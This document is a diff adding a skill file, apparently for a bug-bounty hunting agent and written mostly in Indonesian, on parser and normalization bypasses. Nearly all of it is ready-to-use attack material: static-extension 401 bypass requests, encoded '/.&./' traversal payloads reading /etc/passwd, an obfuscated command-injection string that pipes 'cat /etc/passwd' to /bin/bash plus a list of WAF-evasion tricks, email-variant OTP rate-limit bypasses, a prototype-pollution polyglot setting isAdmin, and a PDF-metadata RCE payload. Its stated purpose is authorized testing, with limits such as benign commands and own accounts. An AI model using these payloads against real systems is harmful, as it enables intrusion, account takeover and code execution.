@@ -1,0 +1,322 @@
+---
+name: hunt-parser-bypass
+description: Parser & normalization differential bypasses — static-extension 401 bypass (?refID=1/.css), Apache /.&./ traversal, command-injection WAF obfuscation (backslash + $IFS + hex + wildcards), email normalization OTP/rate-limit bypass (plus/dots/case/comments), and prototype-pollution polyglot. Use at the 401/403 gate, when a WAF blocks a payload, when OTP attempts lock, or when filter and backend parse the same input differently.
+---
+
+# HUNT-PARSER-BYPASS — Parser & Normalization Differentials
+
+> **Fase:** Phase 3 (sweep) + gate 401/403 (M12) + Phase 4 (validasi).
+> Root cause-nya satu: **filter/WAF/auth-middleware dan backend/router
+> mem-parse input yang sama dengan aturan berbeda**. Yang menolak bukan yang
+> mengeksekusi.
+>
+> **Pasangan:** `hunt-checklist` M12 (gate 401/403), `security-arsenal`
+> (payload), `hunt-antibot` (WAF), `hunt-nodejs` (prototype pollution),
+> `web2-vuln-classes` §9/§19/§23, `input-validation` (normalization axis),
+> `credential-attack` (rate limit).
+
+## 0. Tiga keluarga differential
+
+| Keluarga | Yang berbeda | Contoh |
+|---|---|---|
+| **Path normalization** | auth filter vs router/static handler | `?refID=1/.css`, `/.&./`, `..;/` |
+| **Token/string normalization** | rate limiter vs account lookup | `victim+1@`, `VICTIM@`, `victim(1)@` |
+| **Serialization/merge** | validator vs deep-merge | `__proto__` + `constructor.prototype` |
+
+Aturan emas: **selalu kirim control request dulu**, simpan status + length +
+body. `200` belum tentu HIT; `200 + data berbeda dari baseline` baru HIT.
+
+---
+
+## 1. Static-extension auth bypass (401/403)
+
+Pola nyata (ASP.NET `UserInfo.aspx`):
+
+```http
+# Control — route ada, protected
+GET /UserInfo.aspx?refID=1 HTTP/1.1
+→ 401 Unauthorized
+
+# Bypass — suffix static extension
+GET /UserInfo.aspx?refID=1/.css HTTP/1.1
+→ 200 OK + mass PII
+```
+
+**Mengapa:** auth filter/IAM melihat suffix `.css` dan menganggap request ke
+static asset (public), sementara router/backend tetap memproses
+`UserInfo.aspx` dan parameter `refID`.
+
+**Varian yang wajib dicoba (bounded, satu per satu):**
+
+```
+?refID=1/.css
+?refID=1/.js
+?refID=1/.ico
+?refID=1/.png
+?refID=1;.css
+?refID=1%2f.css
+?refID=1%2e.css
+?refID=1%00.css
+?refID=1#.css
+?refID=1?.css
+/path/.css
+/path/..;/protected
+```
+
+**Verdict:** `200 + data` yang tidak muncul di baseline = **BYPASSED/HIT**.
+`200` halaman error/login/status-code bug = bukan bypass — catat sebagai
+anomali routing. `401 → 404/405` = peta route, bukan HIT.
+
+---
+
+## 2. Path traversal `/.&./` (dot-segment differential)
+
+Pola nyata (Apache 2.4.58):
+
+```http
+# Control — traversal klasik diblokir
+GET /../../../../../../etc/passwd HTTP/1.1
+→ 400 Bad Request
+
+# Bypass — dot-ampersand segment
+GET /.&./.&./.&./.&./.&./etc/passwd HTTP/1.1
+→ 200 OK + root:x:0:0:...
+```
+
+**Mengapa:** sebagian parser memperlakukan `&` sebagai pemisah/segment noise
+dan menormalkan `/.&./` menjadi `../`; filter traversal klasik tidak
+mengenali bentuk ini. Perlakukan sebagai **empirical bypass**: control →
+exploit → simpan bukti, jangan mengklaim mekanisme internal tanpa source.
+
+**Varian lain yang wajib dicoba:**
+
+```
+/.&./.&./.&./etc/passwd
+/.%26./.%26./etc/passwd
+/%2e%26%2e/%2e%26%2e/etc/passwd
+..%26/..%26/etc/passwd
+....//....//etc/passwd
+..;/..;/etc/passwd
+..%2f..%2fetc%2fpasswd
+%2e%2e%2f%2e%2e%2fetc%2fpasswd
+..%255c..%255cwindows%255cwin.ini
+%c0%ae%c0%ae%c0%afetc/passwd
+```
+
+**Sink yang cocok:** `file`, `filename`, `path`, `page`, `template`, `doc`,
+`download`, `preview`, `load`, `src`, `lang`, `theme` (lihat
+`web2-vuln-classes` §23).
+
+---
+
+## 3. Command injection — WAF obfuscation
+
+Baseline yang diblokir:
+
+```
+?param=cat%20/etc/passwd          → 403 Access Denied
+```
+
+Bypass (payload nyata):
+
+```
+?param=e\c\h\o$IFS-e$IFS'\x63\x61\x74\x20\x2F\x65\x74\x63\x2F\x70\x61\x73\x73\x77\x64'|/???/\b**\h
+→ 200 + root:x:0:0:...
+```
+
+**Breakdown:**
+
+| Bagian | Hasil setelah shell parse |
+|---|---|
+| `e\c\h\o` | `echo` (backslash diabaikan shell) |
+| `$IFS-e` | ` -e` (IFS = space/tab/newline) |
+| `'\x63\x61\x74\x20\x2F...'` | `cat /etc/passwd` (di-decode oleh `echo -e`) |
+| `\|/???/\b**\h` | `\| /bin/bash` (wildcard: `???`→`bin`, `\b**\h`→`bash`) |
+
+Jadi payload setara:
+
+```bash
+echo -e 'cat /etc/passwd' | /bin/bash
+```
+
+WAF melihat string acak/hex; shell merekonstruksi command asli.
+
+**Varian obfuscation yang wajib dicoba:**
+
+```bash
+# Spasi
+$IFS
+${IFS}
+$'\x20'
+%09
+${PATH:0:1}
+
+# Keyword
+c'a't
+c"a"t
+c\at
+/???/c?t
+$(printf '\x63\x61\x74')
+$'\x63\x61\x74'
+
+# Pipe / eksekusi
+|/???/\b**\h
+|/bin/bas\h
+|sh
+`...`
+$(...)
+
+# Brace / variable
+{cat,/etc/passwd}
+${HOME:0:1}
+```
+
+**Proof:** gunakan command benign (`id`, `whoami`, `hostname`) atau OOB
+(`nslookup UNIQUE.oob`, `curl` ke collaborator). Time-based `sleep 5` hanya
+untuk konfirmasi. Jangan pernah `rm`, `mkfs`, fork bomb, atau reverse shell.
+
+**Catatan detection-side (aacle_):** WAF yang baik men-decode berulang sampai
+stabil lalu menjalankan signature, dan menandai mixed-encoding/escape
+berulang. Ini alasan payload di atas lolos di WAF yang hanya match string
+mentah — sekaligus petunjuk bahwa variasi encoding masih layak dicoba.
+
+---
+
+## 4. Email normalization → OTP / rate-limit bypass
+
+Rate limiter menghitung **string mentah**, sedangkan account lookup
+menormalkan alamat. Setiap varian bisa memberi kuota percobaan baru untuk
+akun yang sama:
+
+```
+victim(1)@example.com      # komentar dalam kurung — diabaikan
+victim(x9)@example.com     # komentar lain
+victim+1@example.com       # plus tag — diabaikan
+v.i.c.t.i.m@example.com    # dot — diabaikan (Gmail)
+VICTIM@example.com         # case — diabaikan
+```
+
+**Prosedur bounded:**
+
+1. Baseline: 3 percobaan salah → akun terkunci / `429`.
+2. Tunggu cooldown, lalu coba varian 1–2 dengan OTP salah.
+3. Jika varian diterima sebagai percobaan baru (bukan `429`/locked) →
+   **rate-limit bypass**.
+4. Jangan spam; maksimal beberapa percobaan per varian. Fokus pada bukti
+   bahwa counter terpisah, bukan menebak OTP 1 juta kali.
+
+**Perluas ke:** password reset, signup, invite, coupon, SMS OTP (normalisasi
+nomor: `+1`, `001`, spasi, dash, leading zero), dan header `X-Forwarded-For`
+bila limiter berbasis IP.
+
+**Severity:** rate-limit bypass saja = Medium/High tergantung dampak; jika
+bisa brute-force OTP 6 digit tanpa lockout → High/Critical (ATO).
+
+---
+
+## 5. Prototype pollution polyglot (serialization differential)
+
+Payload satu-shot (JSON body):
+
+```json
+{
+  "__proto__": {
+    "path": "/brutepp",
+    "brutepp": "brutepp",
+    "isAdmin": true,
+    "role": "admin"
+  },
+  "constructor": {
+    "prototype": {
+      "path": "/brutepp",
+      "brutepp": "brutepp",
+      "isAdmin": true,
+      "role": "admin"
+    }
+  }
+}
+```
+
+**Cara membaca hasil (zero false positive):**
+
+| Key | Fungsi |
+|---|---|
+| `path` | mem-pollute cookie `Path`; response `Set-Cookie: ...; Path=/brutepp` = bukti kuat |
+| `brutepp` | junk key; muncul di response/`for..in`/render = pollution confirmed |
+| `__proto__` + `constructor.prototype` | dua jalur tulis; filter biasanya hanya memblokir salah satu |
+| `isAdmin` / `role` | payoff: endpoint gated yang mengecek plain object berubah dari public → admin |
+| `sessions[token]` | jika token tak dikenal dibaca dari plain object, prototype lookup bisa memalsukan session |
+
+**Root:** `merge(config, req.body)` / deep-merge tanpa proteksi
+(CVE-2019-7609 Kibana, CVSS 10). Test baseline `/admin` → public, POST
+`/profile` payload, lalu `/admin` → panel admin; cek juga `Set-Cookie` dan
+`/me`.
+
+**Varian:** query `?__proto__[isAdmin]=true`, `?constructor[prototype][role]=admin`,
+`application/x-www-form-urlencoded`, `qs`/`lodash.merge`/`deepmerge`.
+Detail chain → `hunt-nodejs` Phase 2–3.
+
+---
+
+## 6. File metadata / parser differential
+
+Developer sering hanya memvalidasi **ekstensi** file upload. Metadata,
+description, filename, dan alt-text bisa masuk ke PDF engine/template:
+
+```http
+POST /forms/pdfengines/metadata/write HTTP/2
+Content-Type: multipart/form-data; boundary=...
+
+--...
+Content-Disposition: form-data; name="files"; filename="dark.pdf"
+Content-Type: application/pdf
+%PDF-1.4
+...
+--...
+Content-Disposition: form-data; name="metadata"
+
+{"Title":"...","n-Title":${PDFVersion};${_=qx(id)}"}
+--...
+```
+
+Response PDF metadata berisi `uid=1001(...)` = **RCE** (contoh Gotenberg).
+Uji juga: EXIF, SVG, DOCX/XLSX XML, filename, description, alt-text,
+`Content-Disposition`, dan template PDF header/footer.
+
+**Proof:** error-based (stack trace), blind OOB, atau output di metadata.
+Jangan unggah file berbahaya yang bisa dieksekusi user lain; gunakan akun
+sendiri dan file minimal.
+
+Detail → `web2-vuln-classes` §9; field metadata → `input-validation`.
+
+---
+
+## 7. Checklist & verdict
+
+- [ ] Control request + baseline body/len/status.
+- [ ] Uji satu keluarga bypass per batch; catat tiap varian.
+- [ ] `200 + data` berbeda baseline = **HIT**; `200` error/login = status-code bug; `401→404/405` = peta.
+- [ ] OTP: bounded, akun sendiri, bukti counter terpisah — bukan brute-force massal.
+- [ ] Command injection: command benign/OOB; no destructive payload.
+- [ ] Prototype pollution: bukti `path` cookie + junk key + endpoint gated.
+- [ ] Catat di `PROBES.md` (M12/BTF) dan `INJECTION-MAP.md`.
+- [ ] Simpan request/response + timestamp; redaksi PII.
+
+## 8. Sumber
+
+- A_Wa3r, WAF evasion with backslashes + `$IFS` + hex + wildcards, X,
+  2026-11-20 — <https://x.com/A_Wa3r/status/2123600884080980257>
+- aacle_, “WAF evasion with weird chars” (detection-side normalization), X,
+  2026-11-19 — <https://x.com/aacle_/status/2123409665841418568>
+- Intigriti, “OTP verification locked after 3 attempts?” (email
+  normalization), X, 2026-11-19 —
+  <https://x.com/intigriti/status/2123357627925094670>
+- taylorjacqhawk, static-extension 401 bypass `?refID=1/.css`, X, 2026-11-18 —
+  <https://x.com/taylorjacqhawk/status/2122884620316475827>
+- SirBagoza, `/.&./` path traversal, X, 2026-11-18 —
+  <https://x.com/SirBagoza/status/2122866976183710164>
+- BRuteLogic, Server-Side Prototype Pollution Polyglot, X, 2026-11-17 —
+  <https://x.com/BRuteLogic/status/2122692483754979435>
+- darkshadow2bd, RCE via PDF metadata, X, 2026-11-16 —
+  <https://x.com/darkshadow2bd/status/2122229634125426943>
+- Ringkasan lengkap + gambar: `../_shared/resources/field-tips-2026-11.md`
